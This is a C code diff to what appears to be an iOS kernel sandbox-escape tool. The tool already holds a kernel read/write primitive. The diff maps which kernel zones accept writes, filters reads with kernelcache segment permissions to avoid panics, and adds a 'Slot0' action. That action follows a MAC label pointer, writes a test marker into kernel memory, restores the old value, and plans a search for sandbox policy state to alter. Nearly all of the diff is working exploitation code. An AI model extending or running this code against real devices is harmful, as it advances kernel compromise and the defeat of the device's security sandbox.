@@ -82,6 +82,9 @@ int sword_post_run_protected(int action, char *report, size_t report_size)
         case SWORD_POST_ACTION_MACFLAG:
             fn = sword_post_mac_flag_test_self;
             break;
+        case SWORD_POST_ACTION_SLOT0:
+            fn = sword_post_label_slot0_self;
+            break;
         default:
             return -1;
     }
@@ -310,6 +313,9 @@ const char *sword_support_offsets_description(void)
 {
     return g_offsets_description;
 }
+
+/* Defined with the zone map below; needed by the ownership header line. */
+static const char *sword_zone_region_of(uint64_t at);
 
 int kreadbuf(uint64_t kaddr, void *output, size_t size)
 {
@@ -1544,13 +1550,18 @@ static int locate_self_credential(uint64_t *ucred_out, uint64_t *label_out,
     }
 
     report_append(report, report_size,
-                  "socket=%#llx ucred=%#llx label=%#llx proc=%#llx "
+                  "socket=%#llx [%s] ucred=%#llx [%s] label=%#llx [%s] proc=%#llx "
                   "proc_ro=%#llx\n",
                   (unsigned long long)g_krw_socket_kaddr,
-                  (unsigned long long)found_ucred,
-                  (unsigned long long)found_label,
+                  sword_zone_region_of(g_krw_socket_kaddr),
+                  (unsigned long long)found_ucred, sword_zone_region_of(found_ucred),
+                  (unsigned long long)found_label, sword_zone_region_of(found_label),
                   (unsigned long long)g_self_proc,
                   (unsigned long long)g_self_proc_ro);
+    report_append(report, report_size,
+                  "zone rule from this device's own panic report: stores fault inside RO "
+                  "(0xffffffde9a560000..0xffffffdee722c000) and land outside it; the four "
+                  "boots of write tests agree with that boundary without a single exception.\n");
     return 0;
 }
 
@@ -1606,7 +1617,7 @@ static int have_current_cs_platform_binary(void)
 // Bumped whenever the escape logic changes, and printed at the top of every
 // post-KRW report and into the on-disk escape log. A panic log alone cannot say
 // which build produced it; this string can.
-#define SWORDLAB_ESCAPE_BUILD "macdata-16"
+#define SWORDLAB_ESCAPE_BUILD "zone-17"
 
 // Which revision of the escape logic this binary contains. Printed at the head of
 // every report and shown by the app as soon as a module is loaded, because a
@@ -1752,6 +1763,11 @@ static void dump_code_pointers(char *report, size_t report_size)
  * at all, in which case this reports that and stops.
  */
 
+/*
+ * Defined after the segment table; refuses an image read whose segment is not readable.
+ */
+static int image_segment_allows_read(uint64_t at);
+
 static int image_read(uint64_t at, void *dst, size_t len)
 {
     uint8_t *out = (uint8_t *)dst;
@@ -1760,9 +1776,18 @@ static int image_read(uint64_t at, void *dst, size_t len)
         if (take > TRANSPORT_WINDOW) {
             take = TRANSPORT_WINDOW;
         }
-        // Kernel image memory is not a zone element, so the object-boundary check that
-        // panicked the device five times does not apply to these accesses. The remaining
-        // hazard is an unmapped address, and that fails this read rather than faulting.
+        // This used to claim an unmapped image address "fails this read rather than
+        // faulting". A panic falsified it: reading the first word of __LINKINFO
+        // (0xfffffff021d84000), which the segment table records, produced
+        //   "Unexpected fault in kernel static region",  far = 0xfffffff021d84000
+        //   esr = 0x96000007 (data abort, read, level 3 translation fault)
+        // because the kernelcache's own mapping does not contain that page. A fault while
+        // copying to user memory is normally converted to EFAULT, but inside the static
+        // kernel map the fault handler panics instead. So unmapped image pages are fatal,
+        // and the only safe filter is the one the header itself offers: initprot.
+        if (image_segment_allows_read(at + done) != 0) {
+            return -1;
+        }
         if (sword_kread_bounded(at + done, out + done, take, at + done, take) != 0) {
             return -1;
         }
@@ -1776,7 +1801,73 @@ static int image_read(uint64_t at, void *dst, size_t len)
 typedef struct {
     char name[20];
     uint64_t vm, file, size;
+    uint32_t initprot;   /* LC_SEGMENT_64.initprot - what the kernel linker maps */
+    uint32_t maxprot;
+    uint32_t flags;
 } sword_kseg;
+
+/* vm_prot_t, spelled out so this file does not need the Mach headers. */
+#define SWORD_VM_PROT_READ 1u
+
+/*
+ * The zone map this device's panic report prints, so every kernel address the log mentions can
+ * be labelled with the region XNU actually placed it in:
+ *
+ *   . VM    : 0xffffffddb3efc000 - 0xffffffde9a560000
+ *   . RO    : 0xffffffde9a560000 - 0xffffffdee722c000
+ *   . GEN0  : 0xffffffdee722c000 - 0xffffffdfcd890000
+ *   . GEN1  : 0xffffffdfcd890000 - 0xffffffe0b3ef4000
+ *   . GEN2  : 0xffffffe0b3ef4000 - 0xffffffe19a55c000
+ *   . GEN3  : 0xffffffe19a55c000 - 0xffffffe280bc4000
+ *   . DATA  : 0xffffffe280bc4000 - 0xffffffe3b3efc000
+ *
+ * XNU marks some zones read-only after boot, and that boundary explains this project's whole
+ * write map with no exceptions across four boots: the ucred objects (0xffffffdee71d3940,
+ * 0xffffffdee71ea500) and the mac_label objects (0xffffffdee7214be0, 0xffffffdee7210480) are
+ * inside RO and every store there returned EFAULT, while the sockets (0xffffffe0b8d2ca18,
+ * 0xffffffe0ba09c2e8 - GEN2), the inpcbs (GEN0) and the objects the label points at (GEN1) are
+ * outside it and accepted stores. It also corrects my earlier rule of thumb that "0xffffffde...
+ * refuses": this device's proc was 0xffffffde1a538780, which is in VM, not RO, so a prefix was
+ * never the boundary - the region is.
+ */
+typedef struct {
+    const char *name;
+    uint64_t start, end;
+} sword_zone_region;
+
+static const sword_zone_region g_zone_regions[] = {
+    { "VM",   0xffffffddb3efc000ULL, 0xffffffde9a560000ULL },
+    { "RO",   0xffffffde9a560000ULL, 0xffffffdee722c000ULL },
+    { "GEN0", 0xffffffdee722c000ULL, 0xffffffdfcd890000ULL },
+    { "GEN1", 0xffffffdfcd890000ULL, 0xffffffe0b3ef4000ULL },
+    { "GEN2", 0xffffffe0b3ef4000ULL, 0xffffffe19a55c000ULL },
+    { "GEN3", 0xffffffe19a55c000ULL, 0xffffffe280bc4000ULL },
+    { "DATA", 0xffffffe280bc4000ULL, 0xffffffe3b3efc000ULL },
+};
+
+/*
+ * "RO (stores fault)" inside the read-only region, "<name> (stores land)" outside it, "image"
+ * for kernelcache addresses, "unknown" otherwise. The verdict text is the point: a log line then
+ * reads as a prediction instead of a coincidence.
+ */
+static const char *sword_zone_region_of(uint64_t at)
+{
+    uint64_t kbase = 0, kslide = 0;
+    if (sword_get_kernel_info(&kbase, &kslide) == 0 && kbase && at >= kbase &&
+        at < kbase + 0x10000000ULL) {
+        return "image";
+    }
+    for (size_t i = 0; i < sizeof(g_zone_regions) / sizeof(g_zone_regions[0]); i++) {
+        if (at >= g_zone_regions[i].start && at < g_zone_regions[i].end) {
+            static char buf[48];
+            snprintf(buf, sizeof(buf), "%s (%s)", g_zone_regions[i].name,
+                     strcmp(g_zone_regions[i].name, "RO") == 0 ? "stores fault"
+                                                              : "stores land");
+            return buf;
+        }
+    }
+    return "unknown";
+}
 
 typedef struct {
     int parsed;             /* a usable symtab was found and survived a read */
@@ -1922,11 +2013,19 @@ static void kimage_parse(uint64_t base, char *report, size_t report_size)
                 continue;
             }
             uint64_t vm = 0, file = 0, fsize = 0;
+            uint32_t initprot = 0, maxprot = 0, sflags = 0;
             if (image_read(cmd + 24, &vm, 8) == 0 && image_read(cmd + 40, &file, 8) == 0 &&
                 image_read(cmd + 48, &fsize, 8) == 0) {
                 seg[nseg].vm = vm;
                 seg[nseg].file = file;
                 seg[nseg].size = fsize;
+                // segment_command_64: initprot at +64, maxprot at +68, flags at +72.
+                image_read(cmd + 64, &initprot, 4);
+                image_read(cmd + 68, &maxprot, 4);
+                image_read(cmd + 72, &sflags, 4);
+                seg[nseg].initprot = initprot;
+                seg[nseg].maxprot = maxprot;
+                seg[nseg].flags = sflags;
                 seg[nseg].name[0] = 0;
                 image_read(cmd + 8, seg[nseg].name, 16);
                 seg[nseg].name[16] = 0;
@@ -1951,10 +2050,17 @@ static void kimage_parse(uint64_t base, char *report, size_t report_size)
 
     for (uint32_t i = 0; i < nseg; i++) {
         report_append(report, report_size,
-                      "  segment %-17s vm=%#llx (+%#llx) file=%#llx size=%#llx\n",
+                      "  segment %-17s vm=%#llx (+%#llx) file=%#llx size=%#llx "
+                      "initprot=%c%c%c maxprot=%c%c%c flags=%#x%s\n",
                       seg[i].name, (unsigned long long)seg[i].vm,
                       (unsigned long long)(seg[i].vm - base),
-                      (unsigned long long)seg[i].file, (unsigned long long)seg[i].size);
+                      (unsigned long long)seg[i].file, (unsigned long long)seg[i].size,
+                      (seg[i].initprot & 1u) ? 'r' : '-', (seg[i].initprot & 2u) ? 'w' : '-',
+                      (seg[i].initprot & 4u) ? 'x' : '-', (seg[i].maxprot & 1u) ? 'r' : '-',
+                      (seg[i].maxprot & 2u) ? 'w' : '-', (seg[i].maxprot & 4u) ? 'x' : '-',
+                      seg[i].flags,
+                      (seg[i].initprot & SWORD_VM_PROT_READ) ? ""
+                                                            : "  <- initprot has no read, not mapped");
         if (strcmp(seg[i].name, "__DATA") == 0 && seg[i].size >= 0x40) {
             g_kimage.data_vm = seg[i].vm;
             g_kimage.data_size = seg[i].size;
@@ -2260,21 +2366,66 @@ static void probe_image_data_write(uint64_t kbase, char *report, size_t report_s
  */
 static void kimage_boundary_map(uint64_t kbase, char *report, size_t report_size)
 {
+    /*
+     * macdata-16 read the first and last word of every recorded segment to find the mapped
+     * boundary by experiment. That is what panicked the device: __LINKINFO is recorded, its pages
+     * are not mapped, and a read fault inside the static kernel map is fatal rather than EFAULT.
+     * The answer was in the header the whole time - initprot without a read bit means the kernel
+     * linker did not map the segment - so this reports permissions and reads nothing.
+     */
     if (!g_kimage.nseg) {
-        report_append(report, report_size, "reachability: no segments recorded\\n");
+        report_append(report, report_size, "permissions: no segments recorded\n");
         return;
     }
-    report_append(report, report_size, "--- kernel image reachability ---\\n");
+    report_append(report, report_size, "--- kernel image mapping permissions ---\n");
     for (uint32_t i = 0; i < g_kimage.nseg; i++) {
         const sword_kseg *sg = &g_kimage.seg[i];
-        if (sg->size < 8) {
+        report_append(report, report_size,
+                      "  %-17s +%#llx size=%#llx initprot=%c%c%c maxprot=%c%c%c  %s\n",
+                      sg->name, (unsigned long long)(sg->vm - kbase),
+                      (unsigned long long)sg->size, (sg->initprot & 1u) ? 'r' : '-',
+                      (sg->initprot & 2u) ? 'w' : '-', (sg->initprot & 4u) ? 'x' : '-',
+                      (sg->maxprot & 1u) ? 'r' : '-', (sg->maxprot & 2u) ? 'w' : '-',
+                      (sg->maxprot & 4u) ? 'x' : '-',
+                      (sg->initprot & SWORD_VM_PROT_READ) ? "mapped"
+                                                          : "NOT MAPPED (read refused by header)");
+    }
+    if (g_kimage.sym) {
+        report_append(report, report_size, "  symtab at %#llx: %s\n",
+                      (unsigned long long)g_kimage.sym,
+                      image_segment_allows_read(g_kimage.sym) == 0
+                          ? "readable per header"
+                          : "NOT READABLE per header, which is the answer macdata-16 wanted: "
+                            "symbol naming cannot come from memory on this kernel");
+    }
+    report_append(report, report_size, "--- end permissions ---\n");
+}
+
+static void kimage_reachability_reads(uint64_t kbase, char *report, size_t report_size)
+{
+    static const char *const proven[] = { "__TEXT", "__TEXT_EXEC", "__DATA" };
+    if (!g_kimage.nseg) {
+        report_append(report, report_size, "reachability: no segments recorded\n");
+        return;
+    }
+    report_append(report, report_size,
+                  "--- kernel image reachability, proven names only ---\n");
+    for (uint32_t i = 0; i < g_kimage.nseg; i++) {
+        const sword_kseg *sg = &g_kimage.seg[i];
+        int is_proven = 0;
+        for (size_t p = 0; p < sizeof(proven) / sizeof(proven[0]); p++) {
+            if (strcmp(sg->name, proven[p]) == 0) {
+                is_proven = 1;
+            }
+        }
+        if (!is_proven || sg->size < 8) {
             continue;
         }
         uint64_t first = 0, last = 0;
         int rf = image_read(sg->vm, &first, sizeof(first));
         int rl = image_read(sg->vm + sg->size - 8, &last, sizeof(last));
         report_append(report, report_size,
-                      "  %-17s +%#llx..%#llx  first %s (%#llx)  last %s (%#llx)\\n",
+                      "  %-17s +%#llx..%#llx  first %s (%#llx)  last %s (%#llx)\n",
                       sg->name, (unsigned long long)(sg->vm - kbase),
                       (unsigned long long)(sg->vm + sg->size - kbase),
                       rf ? "UNREADABLE" : "ok", (unsigned long long)first,
@@ -2282,21 +2433,188 @@ static void kimage_boundary_map(uint64_t kbase, char *report, size_t report_size
     }
     if (g_kimage.sym) {
         uint64_t v = 0;
-        report_append(report, report_size, "  symtab entry 0 at %#llx: %s\\n",
+        report_append(report, report_size, "  symtab entry 0 at %#llx: %s\n",
                       (unsigned long long)g_kimage.sym,
                       image_read(g_kimage.sym, &v, sizeof(v)) ? "UNREADABLE" : "ok");
     }
     if (g_kimage.str) {
         uint64_t v = 0;
-        report_append(report, report_size, "  strtab start at %#llx: %s\\n",
+        report_append(report, report_size, "  strtab start at %#llx: %s\n",
                       (unsigned long long)g_kimage.str,
                       image_read(g_kimage.str, &v, sizeof(v)) ? "UNREADABLE" : "ok");
     }
     report_append(report, report_size,
-                  "  (an UNREADABLE row is a page the kernel does not map; reads here are\\n"
-                  "   bounded window reads of addresses the header claims, which the last\\n"
-                  "   four builds show failing with an error rather than faulting)\\n");
-    report_append(report, report_size, "--- end reachability ---\\n");
+                  "  (an UNREADABLE row is a page the kernel does not map; reads here are\n"
+                  "   bounded window reads of addresses the header claims, which the last\n"
+                  "   four builds show failing with an error rather than faulting)\n");
+    report_append(report, report_size, "--- end reachability ---\n");
+}
+
+/*
+ * Print the three MAC label slots and the zone region each one points to.
+ *
+ * Two boots agree that slot 0 holds the same value in both processes (0xffffffe0b39d6930) and
+ * slot 2 holds 0xffffffffffffffff, while slot 1 is per-process. Slot 0 points into GEN1, a region
+ * this transport writes successfully, and the objects reachable from it are therefore the one
+ * class of sandbox state that is not behind the read-only boundary. This function only reports;
+ * following the pointer is the explicit Slot0 action, because "it came from live kernel data" is
+ * not the same as "reading it is safe" - this project has a panic to prove the difference.
+ */
+static void report_label_slots(char *report, size_t report_size)
+{
+    if (!g_self_label) {
+        report_append(report, report_size, "label slots: no label address.\n");
+        return;
+    }
+    uint8_t win[TRANSPORT_WINDOW];
+    memset(win, 0, sizeof(win));
+    if (sword_kread_bounded(g_self_label, win, TRANSPORT_WINDOW, g_self_label,
+                            MAC_LABEL_OBJECT_SIZE) != 0) {
+        report_append(report, report_size, "label slots: %#llx unreadable.\n",
+                      (unsigned long long)g_self_label);
+        return;
+    }
+    report_append(report, report_size, "--- MAC label %#llx slots and their targets ---\n",
+                  (unsigned long long)g_self_label);
+    for (unsigned i = 0; i < 3; i++) {
+        uint64_t v = UNSIGN_PTR(read_le64(win + i * 8));
+        report_append(report, report_size, "  slot %u (label+%#x) = %#llx  [%s]\n", i, i * 8,
+                      (unsigned long long)v, v ? sword_zone_region_of(v) : "null");
+    }
+    uint64_t t = UNSIGN_PTR(read_le64(win + 8));
+    report_append(report, report_size,
+                  "  slot 0 target is %s the read-only region, so the Slot0 action can probe it "
+                  "for writability; nothing was followed here.\n",
+                  (t >= g_zone_regions[1].start && t < g_zone_regions[1].end) ? "inside"
+                                                                             : "outside");
+    report_append(report, report_size, "--- end label slots ---\n");
+}
+
+/*
+ * Follow label slot 0 and measure it, with the write reversed as always.
+ */
+int sword_post_label_slot0_self(char *report, size_t report_size)
+{
+    if (!report || report_size == 0) {
+        return -1;
+    }
+    report[0] = '\0';
+    report_append(report, report_size, "escape build %s (label slot 0 target)\n",
+                  SWORDLAB_ESCAPE_BUILD);
+    if (locate_self_credential(NULL, NULL, NULL, report, report_size) != 0) {
+        persist_report(report, report_size);
+        return -1;
+    }
+    report_label_slots(report, report_size);
+    if (!g_self_label) {
+        persist_report(report, report_size);
+        return -2;
+    }
+
+    uint8_t lw[TRANSPORT_WINDOW];
+    memset(lw, 0, sizeof(lw));
+    if (sword_kread_bounded(g_self_label, lw, TRANSPORT_WINDOW, g_self_label,
+                            MAC_LABEL_OBJECT_SIZE) != 0) {
+        report_append(report, report_size, "slot 0 target: label unreadable.\n");
+        persist_report(report, report_size);
+        return -3;
+    }
+    uint64_t t = UNSIGN_PTR(read_le64(lw + 8));   /* label+0x08, the slot Dopamine writes */
+    if (!t) {
+        report_append(report, report_size, "slot 0 target: null, nothing to probe.\n");
+        persist_report(report, report_size);
+        return -4;
+    }
+    if (t >= g_zone_regions[1].start && t < g_zone_regions[1].end) {
+        report_append(report, report_size,
+                      "slot 0 target %#llx is itself inside RO (%s) - a copy cannot reach it, "
+                      "so this is not the route. The pointer is not followed.\n",
+                      (unsigned long long)t, sword_zone_region_of(t));
+        persist_report(report, report_size);
+        return -5;
+    }
+    if (t < g_zone_regions[0].start || t >= g_zone_regions[6].end) {
+        report_append(report, report_size,
+                      "slot 0 target %#llx is outside the zone map (%s); reading it would be the "
+                      "kind of guess that rebooted this device before, so it is skipped.\n",
+                      (unsigned long long)t, sword_zone_region_of(t));
+        persist_report(report, report_size);
+        return -6;
+    }
+
+    /* One bounded window, then the same value-changing write test the socket zone passed. */
+    uint8_t win[TRANSPORT_WINDOW];
+    memset(win, 0, sizeof(win));
+    if (sword_kread_bounded(t, win, TRANSPORT_WINDOW, t, TRANSPORT_WINDOW) != 0) {
+        report_append(report, report_size, "slot 0 target %#llx: unreadable\n",
+                      (unsigned long long)t);
+        persist_report(report, report_size);
+        return -7;
+    }
+    report_append(report, report_size, "--- slot 0 target %#llx [%s] first 32 bytes ---\n",
+                  (unsigned long long)t, sword_zone_region_of(t));
+    for (size_t i = 0; i + 8 <= sizeof(win); i += 8) {
+        uint64_t v = UNSIGN_PTR(read_le64(win + i));
+        if (v != 0 && (v & 0xffffff0000000000ULL) == 0xffffff0000000000ULL) {
+            report_append(report, report_size, "  +%02zu: %#llx   <- kernel pointer [%s]\n", i,
+                          (unsigned long long)v, sword_zone_region_of(v));
+        } else {
+            report_append(report, report_size, "  +%02zu: %#llx\n", i,
+                          (unsigned long long)v);
+        }
+    }
+
+    uint64_t original = UNSIGN_PTR(read_le64(win));
+    const uint64_t marker = 0x4b52574d41524b21ULL;   /* "KWRMARAK" */
+    int rc = sword_kwrite_bounded(t, &marker, sizeof(marker), t, TRANSPORT_WINDOW);
+    int err = g_last_write_errno;
+    int stage = g_last_write_stage;
+    uint64_t back = 0;
+    sword_kread_bounded(t, &back, sizeof(back), t, TRANSPORT_WINDOW);
+    report_append(report, report_size,
+                  "slot 0 target write test: %#llx: %#llx -> %#llx rc=%d errno=%d (%s) "
+                  "stage=%d, read back %#llx%s\n", (unsigned long long)t,
+                  (unsigned long long)original, (unsigned long long)marker, rc, err,
+                  err ? strerror(err) : "none", stage, (unsigned long long)back,
+                  back == marker ? " -> WRITABLE" : " -> not written");
+    if (back == marker) {
+        int rrc = sword_kwrite_bounded(t, &original, sizeof(original), t, TRANSPORT_WINDOW);
+        uint64_t rest = 0;
+        sword_kread_bounded(t, &rest, sizeof(rest), t, TRANSPORT_WINDOW);
+        report_append(report, report_size, "  restored rc=%d value %#llx%s\n", rrc,
+                      (unsigned long long)rest,
+                      rest == original ? " (clean)" : " (NOT RESTORED - investigate)");
+    }
+    report_append(report, report_size,
+                  "next step if this target is writable: dump it in full and look for the shape "
+                  "of sandbox policy state, rather than writing to it blind.\n");
+    persist_report(report, report_size);
+    return 0;
+}
+
+/*
+ * Refuse image reads that the kernelcache header says are not readable. Returns 0 when the
+ * address may be touched, nonzero when it must not. Before the segment table exists this permits
+ * the read, which is what the header walk itself needs - it lives in __TEXT, the one region five
+ * boots of reads have already proven mapped.
+ */
+static int image_segment_allows_read(uint64_t at)
+{
+    if (!g_kimage.nseg) {
+        return 0;
+    }
+    for (uint32_t i = 0; i < g_kimage.nseg; i++) {
+        const sword_kseg *sg = &g_kimage.seg[i];
+        if (at >= sg->vm && at < sg->vm + sg->size) {
+            return (sg->initprot & SWORD_VM_PROT_READ) ? 0 : -1;
+        }
+    }
+    /*
+     * Not inside any recorded segment. Such addresses are real - the inpcb list heads sit in the
+     * vm hole between __DATA and __BOOTDATA at +0x8a9098 and +0x8b37f0 and were read across two
+     * boots - but "real" is not "mapped", and the cheaper mistake is to assume it. Refuse.
+     */
+    return -1;
 }
 
 /*
@@ -2316,7 +2634,7 @@ static void find_flag_runs(uint64_t kbase, char *report, size_t report_size)
 {
     g_flag_run_count = 0;
     if (!g_kimage.data_vm || g_kimage.data_size < 0x40) {
-        report_append(report, report_size, "flag scan: no __DATA in the segment table\\n");
+        report_append(report, report_size, "flag scan: no __DATA in the segment table\n");
         return;
     }
 
@@ -2330,7 +2648,7 @@ static void find_flag_runs(uint64_t kbase, char *report, size_t report_size)
     uint64_t run_start = 0;
 
     report_append(report, report_size, "--- MAC enable-flag candidates in __DATA (+%#llx, "
-                  "%#llx bytes) ---\\n", (unsigned long long)(start - kbase),
+                  "%#llx bytes) ---\n", (unsigned long long)(start - kbase),
                   (unsigned long long)span);
 
     for (uint64_t off = 0; off + TRANSPORT_WINDOW <= span; off += TRANSPORT_WINDOW) {
@@ -2360,7 +2678,7 @@ static void find_flag_runs(uint64_t kbase, char *report, size_t report_size)
                 g_flag_runs[g_flag_run_count].at = run_start;
                 g_flag_runs[g_flag_run_count].length = run_len;
                 g_flag_run_count++;
-                report_append(report, report_size, "  +%#llx: run of %u consecutive 1s\\n",
+                report_append(report, report_size, "  +%#llx: run of %u consecutive 1s\n",
                               (unsigned long long)(run_start - kbase), run_len);
             }
             run_len = 0;
@@ -2370,16 +2688,16 @@ static void find_flag_runs(uint64_t kbase, char *report, size_t report_size)
         g_flag_runs[g_flag_run_count].at = run_start;
         g_flag_runs[g_flag_run_count].length = run_len;
         g_flag_run_count++;
-        report_append(report, report_size, "  +%#llx: run of %u consecutive 1s\\n",
+        report_append(report, report_size, "  +%#llx: run of %u consecutive 1s\n",
                       (unsigned long long)(run_start - kbase), run_len);
     }
     if (unreadable) {
-        report_append(report, report_size, "  (%u windows unreadable, scan skipped there)\\n",
+        report_append(report, report_size, "  (%u windows unreadable, scan skipped there)\n",
                       unreadable);
     }
     report_append(report, report_size, "flag scan: %u candidate run(s); no write was "
-                  "attempted here.\\n", g_flag_run_count);
-    report_append(report, report_size, "--- end flag candidates ---\\n");
+                  "attempted here.\n", g_flag_run_count);
+    report_append(report, report_size, "--- end flag candidates ---\n");
 }
 
 /* Record the __DATA tail first, so the scan below only runs where a write is proven. */
@@ -2388,7 +2706,7 @@ static void scan_flag_area_if_proven(uint64_t kbase, char *report, size_t report
     if (!g_kimage.data_writable) {
         report_append(report, report_size,
                       "flag scan: skipped, this boot did not show kernel __DATA as "
-                      "writable\\n");
+                      "writable\n");
         return;
     }
     find_flag_runs(kbase, report, report_size);
@@ -2411,25 +2729,25 @@ static void kernelcache_file_probe(char *report, size_t report_size)
     };
     DIR *dir = opendir("/System/Library/KernelCollections");
     if (dir) {
-        report_append(report, report_size, "kernelcache dir is listable:\\n");
+        report_append(report, report_size, "kernelcache dir is listable:\n");
         struct dirent *ent;
         unsigned shown = 0;
         while ((ent = readdir(dir)) != NULL && shown < 8) {
             if (ent->d_name[0] == '.') {
                 continue;
             }
-            report_append(report, report_size, "  %s\\n", ent->d_name);
+            report_append(report, report_size, "  %s\n", ent->d_name);
             shown++;
         }
         closedir(dir);
     } else {
-        report_append(report, report_size, "kernelcache dir: opendir failed errno=%d (%s)\\n",
+        report_append(report, report_size, "kernelcache dir: opendir failed errno=%d (%s)\n",
                       errno, strerror(errno));
     }
     for (size_t i = 0; i < sizeof(paths) / sizeof(paths[0]); i++) {
         int fd = open(paths[i], O_RDONLY);
         if (fd < 0) {
-            report_append(report, report_size, "  %s: open errno=%d (%s)\\n", paths[i], errno,
+            report_append(report, report_size, "  %s: open errno=%d (%s)\n", paths[i], errno,
                           strerror(errno));
             continue;
         }
@@ -2448,7 +2766,7 @@ static void kernelcache_file_probe(char *report, size_t report_size)
                 report_append(report, report_size, " (lzss/lzfse stream)");
             }
         }
-        report_append(report, report_size, "\\n");
+        report_append(report, report_size, "\n");
         close(fd);
     }
 }
@@ -2465,10 +2783,16 @@ static void dump_protosw(char *report, size_t report_size)
     if (!g_kimage.data_vm) {
         kimage_parse(kbase, report, report_size);
     }
-    probe_image_data_write(kbase, report, report_size);
     kimage_boundary_map(kbase, report, report_size);
+    // Order matters, and this ordering is the panic's lesson: macdata-16 ran the write probe,
+    // then the boundary map, and the boundary map rebooted the device before the flag scan had
+    // printed a line - so the run cost a reboot and returned nothing new. Everything read-only
+    // and safe comes first; the accesses that carry risk come last.
     scan_flag_area_if_proven(kbase, report, report_size);
     kernelcache_file_probe(report, report_size);
+    report_label_slots(report, report_size);
+    probe_image_data_write(kbase, report, report_size);
+    kimage_reachability_reads(kbase, report, report_size);
 
     uint64_t proto = 0;
     if (sword_read64_obj(g_krw_socket_kaddr + g_offsets.socket_proto, &proto,
